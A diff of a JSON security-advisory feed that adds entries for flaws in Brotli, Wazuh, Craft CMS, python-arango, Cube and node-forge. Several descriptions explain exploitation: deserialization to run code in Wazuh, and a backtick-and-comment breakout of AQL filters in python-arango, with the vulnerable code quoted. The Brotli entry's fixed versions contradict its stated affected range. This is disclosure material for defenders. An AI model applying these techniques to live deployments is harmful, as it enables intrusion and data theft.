@@ -1,7 +1,92 @@
 {
-  "generatedAt": "2026-12-29T23:03:24.835Z",
+  "generatedAt": "2026-12-30T04:52:02.891Z",
   "count": 1000,
   "advisories": [
+    {
+      "id": "CVE-2026-111497",
+      "ghsaId": "GHSA-9v8h-qqgm-4m35",
+      "cve": "CVE-2026-111497",
+      "cwe": "CWE-252",
+      "sev": "critical",
+      "summary": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package",
+      "description": "A buffer overflow vulnerability in the Brotli decoder (c/dec/decode.c) in Google Brotli versions 1.0.3 through 1.2.0 on all platforms allows a remote unauthenticated attacker to corrupt adjacent decoder state memory, disclose sensitive memory contents, cause a denial of service, or potentially execute arbitrary code using a crafted Brotli-compressed stream.\n\nUsers need to update any Brotli libraries or binaries between 1.0.3 through 1.2.0 to the latest available version: 1.0.10 or 1.1.1 or 1.2.1.",
+      "publishedAt": "2026-10-22T15:32:49Z",
+      "updatedAt": "2026-12-29T23:35:15Z",
+      "url": "https://github.com/advisories/GHSA-9v8h-qqgm-4m35",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111497",
+        "https://nodejs.org/en/blog/vulnerability/october-2026-security-releases#nodejs-brotli-decoder-out-of-bounds-write-permits-remote-code-execution-cve-2026-111497---high",
+        "https://github.com/google/brotli/commit/0ed4268a4401abcb4472096340477cf4af7d1a2b",
+        "https://github.com/google/brotli/commit/50a9b70a4d5e1443fc40927952276b68fffa83a0",
+        "https://github.com/google/brotli/commit/b418fa81c48262a86a95332b0bc6d62c30aa78b6",
+        "https://github.com/google/brotli/commit/da9806362874b9bd4b552a3af360b5d6347beb12",
+        "https://github.com/google/brotli/releases/tag/v1.0.10",
+        "https://github.com/google/brotli/releases/tag/v1.1.1",
+        "https://github.com/google/brotli/releases/tag/v1.2.1",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2026-4322.yaml",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/brotlicffi/PYSEC-2026-4323.yaml",
+        "https://nodejs.org/en/blog/vulnerability/october-2026-security-releases"
+      ],
+      "patchUrls": [
+        "https://github.com/google/brotli/commit/0ed4268a4401abcb4472096340477cf4af7d1a2b",
+        "https://github.com/google/brotli/commit/50a9b70a4d5e1443fc40927952276b68fffa83a0",
+        "https://github.com/google/brotli/commit/b418fa81c48262a86a95332b0bc6d62c30aa78b6",
+        "https://github.com/google/brotli/commit/da9806362874b9bd4b552a3af360b5d6347beb12",
+        "https://github.com/miyucy/brotli/pull/65"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "brotli",
+          "ge": "1.0.3",
+          "lt": "1.2.1",
+          "id": "CVE-2026-111497",
+          "ghsaId": "GHSA-9v8h-qqgm-4m35",
+          "cve": "CVE-2026-111497",
+          "cwe": "CWE-252",
+          "sev": "critical",
+          "note": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "brotlicffi",
+          "ge": "1.0.3",
+          "lt": "1.2.1.0",
+          "id": "CVE-2026-111497",
+          "ghsaId": "GHSA-9v8h-qqgm-4m35",
+          "cve": "CVE-2026-111497",
+          "cwe": "CWE-252",
+          "sev": "critical",
+          "note": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "pyarrow",
+          "ge": "0.14.0",
+          "lt": "26.0.1",
+          "id": "CVE-2026-111497",
+          "ghsaId": "GHSA-9v8h-qqgm-4m35",
+          "cve": "CVE-2026-111497",
+          "cwe": "CWE-252",
+          "sev": "critical",
+          "note": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package"
+        },
+        {
+          "ecosystem": "rubygems",
+          "name": "brotli",
+          "ge": "0.2.1",
+          "lt": "0.9.1",
+          "id": "CVE-2026-111497",
+          "ghsaId": "GHSA-9v8h-qqgm-4m35",
+          "cve": "CVE-2026-111497",
+          "cwe": "CWE-252",
+          "sev": "critical",
+          "note": "Brotli: Out-of-bounds write in the Brotli decoder (\"Node2Shell\") also affects the PyPI Brotli package"
+        }
+      ],
+      "kev": true,
+      "epss": 1
+    },
     {
       "id": "CVE-2025-3248",
       "ghsaId": "GHSA-rvqx-wpfh-mfx7",
@@ -1054,6 +1139,46 @@
       ],
       "kev": true,
       "epss": 0.9628
+    },
+    {
+      "id": "CVE-2025-24016",
+      "ghsaId": "GHSA-hcrc-79hj-m3qh",
+      "cve": "CVE-2025-24016",
+      "cwe": "CWE-502",
+      "sev": "critical",
+      "summary": "Wazuh server vulnerable to remote code execution",
+      "description": "### Summary\nAn unsafe deserialization vulnerability allows for remote code execution on Wazuh servers.  \nThe vulnerability can be triggered by anybody with API access (compromised dashboard or Wazuh servers in the cluster) or, in certain configurations, even by a compromised agent.\n\n### Details\nDistributedAPI parameters are a serialized as JSON and deserialized using `as_wazuh_object` (in `framework/wazuh/core/cluster/common.py`). If an attacker manages to inject an unsanitized dictionary in DAPI request/response, they can forge an unhandled exception (`__unhandled_exc__`) to evaluate arbitrary python code.  \n\nUsing the server API, it quite easy to trigger. For example, using the `run_as` endpoint (implemented by `run_as_login` in `api/api/controllers/security_controller.py`): the `auth_context` argument is completely controlled by the attacker, and is forwarded to the master server to handle. By sending a malicious `run_as` request to a worker server, it is possible to execute code on the master server.\n\nIt is also possible to exploit the bug as a compromised agent, in certain configurations.  \nA compromised agent can respond to a `getconfig` request with a malicious JSON object (containing a serialized unhandled exception). If the `getconfig` request was caused because of a server API request to `/agents/{agent_id}/config/{component}/{configuration}` (`api.controllers.agent_controller.get_agent_config`), and the agent is managed by a server other than the one that received the server API request, the unsafe deserialization will occur on the server that received the original server API request.\n\n```\nuser          server A              server B         agent\n  |               |                     |             |\n  | -get-config-> |                     |             |\n  |               | --get-config-dapi-> |             |\n  |               |                     | --getconf-> |\n  |               |                     | <-payload-- |\n  |               X <-----payload------ |             |\n  |               |                     |             |\n```\n\nIt is likely that there are more ways to reach the unsafe deserialization function (`as_wazuh_object`), some of them might even be accessible from different contexts (without credentials, or initiated by a compromised agent). I suggest fixing the root cause instead of attempting to sanitize inputs that reach it. Note that there are multiple other ways to execute arbitrary code in `as_wazuh_object`, easier by usin",
+      "publishedAt": "2025-04-22T16:53:39Z",
+      "updatedAt": "2026-12-29T23:11:12Z",
+      "url": "https://github.com/advisories/GHSA-hcrc-79hj-m3qh",
+      "references": [
+        "https://github.com/wazuh/wazuh/security/advisories/GHSA-hcrc-79hj-m3qh",
+        "https://nvd.nist.gov/vuln/detail/CVE-2025-24016",
+        "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-24016",
+        "https://github.com/advisories/GHSA-hcrc-79hj-m3qh",
+        "https://github.com/github/advisory-database/pull/13401",
+        "https://github.com/wazuh/wazuh/commit/3aadee6d1f3115961036c68b11ca056665e23bc0"
+      ],
+      "patchUrls": [
+        "https://github.com/github/advisory-database/pull/13401",
+        "https://github.com/wazuh/wazuh/commit/3aadee6d1f3115961036c68b11ca056665e23bc0"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/wazuh/wazuh",
+          "ge": "4.4.0",
+          "lt": "4.9.1",
+          "id": "CVE-2025-24016",
+          "ghsaId": "GHSA-hcrc-79hj-m3qh",
+          "cve": "CVE-2025-24016",
+          "cwe": "CWE-502",
+          "sev": "critical",
+          "note": "Wazuh server vulnerable to remote code execution"
+        }
+      ],
+      "kev": true,
+      "epss": 0.9567
     },
     {
       "id": "CVE-2025-11953",
@@ -2351,6 +2476,57 @@
       "epss": 0.3848
     },
     {
+      "id": "CVE-2025-23209",
+      "ghsaId": "GHSA-x684-96hh-833x",
+      "cve": "CVE-2025-23209",
+      "cwe": "CWE-94",
+      "sev": "high",
+      "summary": "Craft CMS has a potential RCE with a compromised security key",
+      "description": "### Impact\n\nThis is an RCE vulnerability that affects Craft 4 and 5 installs where your security key has already been compromised.\n\nhttps://craftcms.com/knowledge-base/securing-craft#keep-your-secrets-secret\n\nAnyone running an unpatched version of Craft with a compromised security key is affected.\n\n### Patches\n\nThis has been patched in Craft 5.5.8 and 4.13.8.\n\n### Workarounds\n\nIf you can't update to a patched version, then rotating your security key and ensuring its privacy will help to migitgate the issue.\n\n### References\n\nhttps://github.com/craftcms/cms/commit/e59e22b30c9dd39e5e2c7fe02c147bcbd004e603",
+      "publishedAt": "2025-01-21T19:48:38Z",
+      "updatedAt": "2026-12-29T23:08:15Z",
+      "url": "https://github.com/advisories/GHSA-x684-96hh-833x",
+      "references": [
+        "https://github.com/craftcms/cms/security/advisories/GHSA-x684-96hh-833x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2025-23209",
+        "https://github.com/craftcms/cms/commit/e59e22b30c9dd39e5e2c7fe02c147bcbd004e603",
+        "https://craftcms.com/knowledge-base/securing-craft#keep-your-secrets-secret",
+        "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-23209",
+        "https://github.com/advisories/GHSA-x684-96hh-833x"
+      ],
+      "patchUrls": [
+        "https://github.com/craftcms/cms/commit/e59e22b30c9dd39e5e2c7fe02c147bcbd004e603"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "craftcms/cms",
+          "ge": "4.0.0-RC1",
+          "lt": "4.13.8",
+          "id": "CVE-2025-23209",
+          "ghsaId": "GHSA-x684-96hh-833x",
+          "cve": "CVE-2025-23209",
+          "cwe": "CWE-94",
+          "sev": "high",
+          "note": "Craft CMS has a potential RCE with a compromised security key"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "craftcms/cms",
+          "ge": "5.0.0-RC1",
+          "lt": "5.5.8",
+          "id": "CVE-2025-23209",
+          "ghsaId": "GHSA-x684-96hh-833x",
+          "cve": "CVE-2025-23209",
+          "cwe": "CWE-94",
+          "sev": "high",
+          "note": "Craft CMS has a potential RCE with a compromised security key"
+        }
+      ],
+      "kev": true,
+      "epss": 0.2354
+    },
+    {
       "id": "CVE-2026-59822",
       "ghsaId": "GHSA-7488-6r32-c95q",
       "cve": "CVE-2026-59822",
@@ -3458,41 +3634,6 @@
       ],
       "kev": true,
       "epss": 0.9692
-    },
-    {
-      "id": "CVE-2025-24016",
-      "ghsaId": "GHSA-hcrc-79hj-m3qh",
-      "cve": "CVE-2025-24016",
-      "cwe": "CWE-502",
-      "sev": "critical",
-      "summary": "Wazuh server vulnerable to remote code execution",
-      "description": "### Summary\nAn unsafe deserialization vulnerability allows for remote code execution on Wazuh servers.  \nThe vulnerability can be triggered by anybody with API access (compromised dashboard or Wazuh servers in the cluster) or, in certain configurations, even by a compromised agent.\n\n### Details\nDistributedAPI parameters are a serialized as JSON and deserialized using `as_wazuh_object` (in `framework/wazuh/core/cluster/common.py`). If an attacker manages to inject an unsanitized dictionary in DAPI request/response, they can forge an unhandled exception (`__unhandled_exc__`) to evaluate arbitrary python code.  \n\nUsing the server API, it quite easy to trigger. For example, using the `run_as` endpoint (implemented by `run_as_login` in `api/api/controllers/security_controller.py`): the `auth_context` argument is completely controlled by the attacker, and is forwarded to the master server to handle. By sending a malicious `run_as` request to a worker server, it is possible to execute code on the master server.\n\nIt is also possible to exploit the bug as a compromised agent, in certain configurations.  \nA compromised agent can respond to a `getconfig` request with a malicious JSON object (containing a serialized unhandled exception). If the `getconfig` request was caused because of a server API request to `/agents/{agent_id}/config/{component}/{configuration}` (`api.controllers.agent_controller.get_agent_config`), and the agent is managed by a server other than the one that received the server API request, the unsafe deserialization will occur on the server that received the original server API request.\n\n```\nuser          server A              server B         agent\n  |               |                     |             |\n  | -get-config-> |                     |             |\n  |               | --get-config-dapi-> |             |\n  |               |                     | --getconf-> |\n  |               |                     | <-payload-- |\n  |               X <-----payload------ |             |\n  |               |                     |             |\n```\n\nIt is likely that there are more ways to reach the unsafe deserialization function (`as_wazuh_object`), some of them might even be accessible from different contexts (without credentials, or initiated by a compromised agent). I suggest fixing the root cause instead of attempting to sanitize inputs that reach it. Note that there are multiple other ways to execute arbitrary code in `as_wazuh_object`, easier by usin",
-      "publishedAt": "2025-04-22T16:53:39Z",
-      "updatedAt": "2025-10-22T19:27:46Z",
-      "url": "https://github.com/advisories/GHSA-hcrc-79hj-m3qh",
-      "references": [
-        "https://github.com/wazuh/wazuh/security/advisories/GHSA-hcrc-79hj-m3qh",
-        "https://nvd.nist.gov/vuln/detail/CVE-2025-24016",
-        "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-24016",
-        "https://github.com/advisories/GHSA-hcrc-79hj-m3qh"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/wazuh/wazuh",
-          "ge": "4.4.0",
-          "lt": "4.9.1",
-          "id": "CVE-2025-24016",
-          "ghsaId": "GHSA-hcrc-79hj-m3qh",
-          "cve": "CVE-2025-24016",
-          "cwe": "CWE-502",
-          "sev": "critical",
-          "note": "Wazuh server vulnerable to remote code execution"
-        }
-      ],
-      "kev": true,
-      "epss": 0.9521
     },
     {
       "id": "CVE-2025-54236",
@@ -17989,6 +18130,46 @@
       "epss": 0.0094
     },
     {
+      "id": "CVE-2026-161190",
+      "ghsaId": "GHSA-p3g4-mcgr-866r",
+      "cve": "CVE-2026-161190",
+      "cwe": "CWE-943",
+      "sev": "high",
+      "summary": "python-arango: AQL Injection via Unsanitized Filter Field Names in `build_filter_conditions()`",
+      "description": "### Vendor advisory\n\n**Fixed in python-arango 8.3.4.**\n\nAffected: python-arango 7.6.1 through 8.3.3. In 7.6.0 and earlier, `Collection.find` sends the filters to `PUT /_api/simple/by-example` and no AQL is built from the keys, so those versions are not affected. python-arango-async has the same defect up to 1.2.3, fixed in 1.2.4, covered by GHSA-x376-cmxx-85c7.\n\nVerification: at 8.3.3, `build_filter_conditions` in `arango/utils.py` writes each filter key into the query text (`doc.{field} == ...`, backtick-quoted only when the key has no dot). At 8.3.4 the key is passed as a bind parameter (`doc[@filter_field_N]`, and for dotted keys each part as its own bind parameter), so no caller-supplied key reaches the query text. `find`, `update_match`, `replace_match` and `delete_match` all build their filters through it. Dotted keys still resolve nested attributes.\n\n### Remediation\n\nUpgrade to python-arango 8.3.4 or later. Until then, do not pass untrusted input as filter field names.\n\n## AQL Injection via Unsanitized Filter Field Names in `build_filter_conditions()`\n\n### Summary\n\n`python-arango` 8.3.3 builds AQL (ArangoDB Query Language) filter clauses by interpolating caller-supplied dictionary **keys** directly into a query string with only backtick-quoting. Because AQL's backtick-delimited identifier syntax can be broken out of with a literal backtick in the key, and the `//` single-line comment discards the trailing debris, an attacker who controls any filter key can bypass or nullify `FILTER` conditions entirely. The result is unauthorized full-collection read (`find`), mass update (`update_match`), mass replace (`replace_match`), and mass delete (`delete_match`) — all without knowledge of valid field values. CVSS base score is **8.8 (High)**.\n\n### Details\n\n`build_filter_conditions()` in `arango/utils.py` iterates over a caller-supplied `filters` dict and constructs an AQL `FILTER` clause through string concatenation:\n\n```python\n# arango/utils.py:124-126\nfor k, v in filters.items():\n    field = k if \".\" in k else f\"`{k}`\"\n    conditions.append(f\"doc.{field} == {json.dumps(v)}\")\n```\n\n**Root cause:** The key `k` is wrapped in backticks only when it contains no `.`. Backtick characters already present in the key are not escaped, and AQL special syntax — including the single-line comment marker `//` and the block comment markers `/* … */` — is never stripped or validated. This is a classic identifier-context injection: the developer assumed backtick-quoting would",
+      "publishedAt": "2026-12-29T23:53:56Z",
+      "updatedAt": "2026-12-29T23:54:02Z",
+      "url": "https://github.com/advisories/GHSA-p3g4-mcgr-866r",
+      "references": [
+        "https://github.com/arangodb/python-arango/security/advisories/GHSA-p3g4-mcgr-866r",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161190",
+        "https://github.com/arangodb/python-arango/pull/407",
+        "https://github.com/arangodb/python-arango/commit/65f5dc66d5ed3c6ca3f906f52a4879901e6fcf6c",
+        "https://github.com/arangodb/python-arango/releases/tag/8.3.4",
+        "https://github.com/advisories/GHSA-p3g4-mcgr-866r"
+      ],
+      "patchUrls": [
+        "https://github.com/arangodb/python-arango/pull/407",
+        "https://github.com/arangodb/python-arango/commit/65f5dc66d5ed3c6ca3f906f52a4879901e6fcf6c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "python-arango",
+          "ge": "7.6.1",
+          "lt": "8.3.4",
+          "id": "CVE-2026-161190",
+          "ghsaId": "GHSA-p3g4-mcgr-866r",
+          "cve": "CVE-2026-161190",
+          "cwe": "CWE-943",
+          "sev": "high",
+          "note": "python-arango: AQL Injection via Unsanitized Filter Field Names in `build_filter_conditions()`"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0093
+    },
+    {
       "id": "CVE-2026-18948",
       "ghsaId": "GHSA-gg2p-37pv-v7fq",
       "cve": "CVE-2026-18948",
@@ -24766,6 +24947,145 @@
       "epss": 0.0074
     },
     {
+      "id": "CVE-2026-161198",
+      "ghsaId": "GHSA-q3h3-j3ww-q67p",
+      "cve": "CVE-2026-161198",
+      "cwe": "CWE-89",
+      "sev": "high",
+      "summary": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request",
+      "description": "### Impact\n\nA specially crafted request may allow an authenticated user to perform SQL injection in Cube deployments that use Apache Pinot or Dremio as a data source, or that connect to Amazon Athena through the JDBC driver. Depending on the data source and configuration, this may bypass row-level security and disclose data the user is not authorized to access, including data belonging to other tenants. The established impact is unauthorized data disclosure; data modification and availability impact have not been established for this finding.\n\n### Affected Versions\n\n- `< 1.4.4`\n- `>= 1.5.0, < 1.6.70`\n- `>= 1.7.0, < 1.7.12`\n\nThese ranges include early Cube releases and exclude patched maintenance releases. The issue applies to both the legacy planner and Tesseract.\n\n### Patches\n\nUpgrade to a patched version:\n\n- [1.7.12](https://github.com/cube-js/cube/blob/v1.7.12/CHANGELOG.md) or later in the 1.7.x release line\n- [1.6.70](https://github.com/cube-js/cube/blob/v1.6.70/CHANGELOG.md) or later in the 1.6.x release line\n- [1.4.4](https://github.com/cube-js/cube/blob/v1.4.4/CHANGELOG.md) or later in the 1.4.x release line\n\nUpdate the affected drivers and their Cube backend dependencies together. These releases also include related updates for Hive and Spark SQL integrations through JDBC, and the ksqlDB and QuestDB drivers.\n\n### Workarounds\n\nUntil an upgrade is possible, restrict access to affected data sources to trusted users. Selecting Tesseract does not mitigate this issue.\n\n### Credits\n\nFound during an internal audit of the database drivers.",
+      "publishedAt": "2026-12-30T00:21:02Z",
+      "updatedAt": "2026-12-30T00:21:07Z",
+      "url": "https://github.com/advisories/GHSA-q3h3-j3ww-q67p",
+      "references": [
+        "https://github.com/cube-js/cube/security/advisories/GHSA-q3h3-j3ww-q67p",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161198",
+        "https://github.com/cube-js/cube/pull/11374",
+        "https://github.com/cube-js/cube/commit/a7437904411cbf268a30bc985c6d5b3b8bbe0e2c",
+        "https://github.com/cube-js/cube/commit/e31ccf0e040bf6df0a0898797552302352b0aa99",
+        "https://github.com/cube-js/cube/commit/e77c44471a720d31b29c7741a8a6040ec5836739",
+        "https://github.com/cube-js/cube/releases/tag/v1.4.4",
+        "https://github.com/cube-js/cube/releases/tag/v1.6.70",
+        "https://github.com/cube-js/cube/releases/tag/v1.7.12",
+        "https://github.com/advisories/GHSA-q3h3-j3ww-q67p"
+      ],
+      "patchUrls": [
+        "https://github.com/cube-js/cube/pull/11374",
+        "https://github.com/cube-js/cube/commit/a7437904411cbf268a30bc985c6d5b3b8bbe0e2c",
+        "https://github.com/cube-js/cube/commit/e31ccf0e040bf6df0a0898797552302352b0aa99",
+        "https://github.com/cube-js/cube/commit/e77c44471a720d31b29c7741a8a6040ec5836739"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/pinot-driver",
+          "lt": "1.4.4",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/pinot-driver",
+          "ge": "1.5.0",
+          "lt": "1.6.70",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/pinot-driver",
+          "ge": "1.7.0",
+          "lt": "1.7.12",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/dremio-driver",
+          "lt": "1.4.4",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/dremio-driver",
+          "ge": "1.5.0",
+          "lt": "1.6.70",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/dremio-driver",
+          "ge": "1.7.0",
+          "lt": "1.7.12",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/jdbc-driver",
+          "lt": "1.4.4",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/jdbc-driver",
+          "ge": "1.5.0",
+          "lt": "1.6.70",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@cubejs-backend/jdbc-driver",
+          "ge": "1.7.0",
+          "lt": "1.7.12",
+          "id": "CVE-2026-161198",
+          "ghsaId": "GHSA-q3h3-j3ww-q67p",
+          "cve": "CVE-2026-161198",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Cube: SQL Injection in the Pinot, Dremio and JDBC drivers via a specially crafted request"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0073
+    },
+    {
       "id": "CVE-2026-154431",
       "ghsaId": "GHSA-fchq-xxfc-3c5m",
       "cve": "CVE-2026-154431",
@@ -25157,6 +25477,43 @@
       ],
       "kev": false,
       "epss": 0.0073
+    },
+    {
+      "id": "CVE-2026-161292",
+      "ghsaId": "GHSA-6pgf-8pq2-6hv6",
+      "cve": "CVE-2026-161292",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Forge: Denial of service via unbounded PBE iteration counts in PKCS#12 and encrypted private keys",
+      "description": "### Summary\n`pkcs12.pkcs12FromAsn1()` and `pki.decryptPrivateKeyInfo()` ran key derivation with the iteration count found in the data, with no upper bound. Key derivation is synchronous, so a crafted PKCS#12 file or encrypted private key of a few hundred bytes blocks the process for hours, and a PKCS#12 MAC count too long for a JavaScript number never finishes. Fixed in node-forge 1.4.5, which adds `forge.pbe.maxIterations` (default 1,000,000).\n\n### Details\nThree places read an iteration count from the data and pass it to pure-JavaScript key derivation without an upper bound:\n\n- PKCS#12 MAC verification (`lib/pkcs12.js`): the count is read with `parseInt()` and can be any length. A positive INTEGER of 129 or more bytes is read as `Infinity`, which passed the `>= 1` check added in 1.4.1 (GHSA-jc66-7q78-782g), and the key derivation loop never ends. The MAC key is derived before the MAC is compared, so the file doesn't need to match the application's password.\n- PBES2 (`lib/pbe.js`, `getCipherForPBES2`): up to 2^31-1 iterations of PBKDF2, which runs in pure JavaScript on this path even in Node.js.\n- PKCS#12 PBE (`lib/pbe.js`, `getCipherForPKCS12PBE`): up to 2^31-1 iterations, run twice (key and IV).\n\nThese are reached by `pkcs12.pkcs12FromAsn1()` (MAC and encrypted bags), `pki.decryptPrivateKeyInfo()` and `pki.decryptRsaPrivateKey()` for \"ENCRYPTED PRIVATE KEY\" PEM. In our tests a million PBKDF2-HMAC-SHA256 iterations take about 5 s, so 2^31-1 iterations take hours, and the event loop is blocked for all of it.\n\nnode-forge 1.4.5 adds `forge.pbe.maxIterations`, default 1,000,000, and rejects larger counts read from PKCS#12 MACs and PBES2 / PKCS#12 PBE parameters before any key derivation. PKCS#12 MAC counts above 2^53-1 are always rejected. Counts chosen when encrypting are not limited. Files from common tools use far fewer iterations (OpenSSL 3 and forge default to 2048); applications that need more can raise the setting.\n\n### Patches\nFixed in node-forge 1.4.5.\n\n### Workarounds\nDon't parse PKCS#12 files or encrypted private keys from untrusted sources, or parse them in a worker or child process with a time limit. Checking the iteration counts before calling forge requires parsing the ASN.1 yourself.\n\n### Related\n- GHSA-jc66-7q78-782g / CVE-2026-118782 (PKCS#12 iteration counts below 1, fixed in 1.4.1): https://github.com/digitalbazaar/forge/security/advisories/GHSA-jc66-7q78-782g\n\n### Proof of concept\n    var forge = require('node-forge');\n    // PKCS#12 with",
+      "publishedAt": "2026-12-29T23:34:25Z",
+      "updatedAt": "2026-12-29T23:34:29Z",
+      "url": "https://github.com/advisories/GHSA-6pgf-8pq2-6hv6",
+      "references": [
+        "https://github.com/digitalbazaar/forge/security/advisories/GHSA-6pgf-8pq2-6hv6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161292",
+        "https://github.com/digitalbazaar/forge/commit/3b567c26cdc34539b2d7cc21e8f330bc90e767c6",
+        "https://github.com/digitalbazaar/forge/releases/tag/v1.4.5",
+        "https://github.com/advisories/GHSA-6pgf-8pq2-6hv6"
+      ],
+      "patchUrls": [
+        "https://github.com/digitalbazaar/forge/commit/3b567c26cdc34539b2d7cc21e8f330bc90e767c6"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "node-forge",
+          "lt": "1.4.5",
+          "id": "CVE-2026-161292",
+          "ghsaId": "GHSA-6pgf-8pq2-6hv6",
+          "cve": "CVE-2026-161292",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Forge: Denial of service via unbounded PBE iteration counts in PKCS#12 and encrypted private keys"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0072
     },
     {
       "id": "CVE-2026-126195",
@@ -37179,6 +37536,75 @@
       "epss": 0.0055
     },
     {
+      "id": "CVE-2026-161196",
+      "ghsaId": "GHSA-2292-gf72-4xc6",
+      "cve": "CVE-2026-161196",
+      "cwe": "CWE-89",
+      "sev": "high",
+      "summary": "Cube: SQL Injection in the Athena driver via a specially crafted request",
+      "description": "### Impact\n\nA specially crafted request may allow an authenticated user to perform SQL injection in Cube deployments that use Amazon Athena as a data source. Depending on the configuration, this may bypass row-level security and disclose data the user is not authorized to access, including data belonging to other tenants. The established impact is unauthorized data disclosure; data modification and availability impact have not been established for this finding.\n\n### Affected Versions\n\n- `< 1.4.4`\n- `>= 1.5.0, < 1.6.70`\n- `>= 1.7.0, < 1.7.12`\n\nThese ranges include early Cube releases and exclude patched maintenance releases. The issue applies to both the legacy planner and Tesseract.\n\n### Patches\n\nUpgrade to a patched version:\n\n- [1.7.12](https://github.com/cube-js/cube/blob/v1.7.12/CHANGELOG.md) or later in the 1.7.x release line\n- [1.6.70](https://github.com/cube-js/cube/blob/v1.6.70/CHANGELOG.md) or later in the 1.6.x release line\n- [1.4.4](https://github.com/cube-js/cube/blob/v1.4.4/CHANGELOG.md) or later in the 1.4.x release line\n\nUpdate the Athena driver and its Cube backend dependencies together.\n\n### Workarounds\n\nUntil an upgrade is possible, restrict access to Athena data sources to trusted users. Selecting Tesseract does not mitigate this issue.\n\n### Credits\n\nFound during an internal audit of the database drivers.",
+      "publishedAt": "2026-12-30T00:18:35Z",
+      "updatedAt": "2026-12-30T00:18:41Z",
+      "url": "https://github.com/advisories/GHSA-2292-gf72-4xc6",
+      "references": [
+        "https://github.com/cube-js/cube/security/advisories/GHSA-2292-gf72-4xc6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-161196",
+        "https://github.com/cube-js/cube/pull/11370",
+        "https://github.com/cube-js/cube/commit/28bf79a409c1fba21e0b84448f03a60a94587e48",
+        "https://github.com/cube-js/cube/commit/5ad0041a1aa7820d16e2566f7ea50ca2227f21c3",
+        "https://github.com/cube-js/cube/commit/5d28530e91a608eba85198735496bd76d66122c9",
+        "https://github.com/cube-js/cube/releases/tag/v1.4.4",
+        "https://github.com/cube-js/cube/releases/tag/v1.6.70",
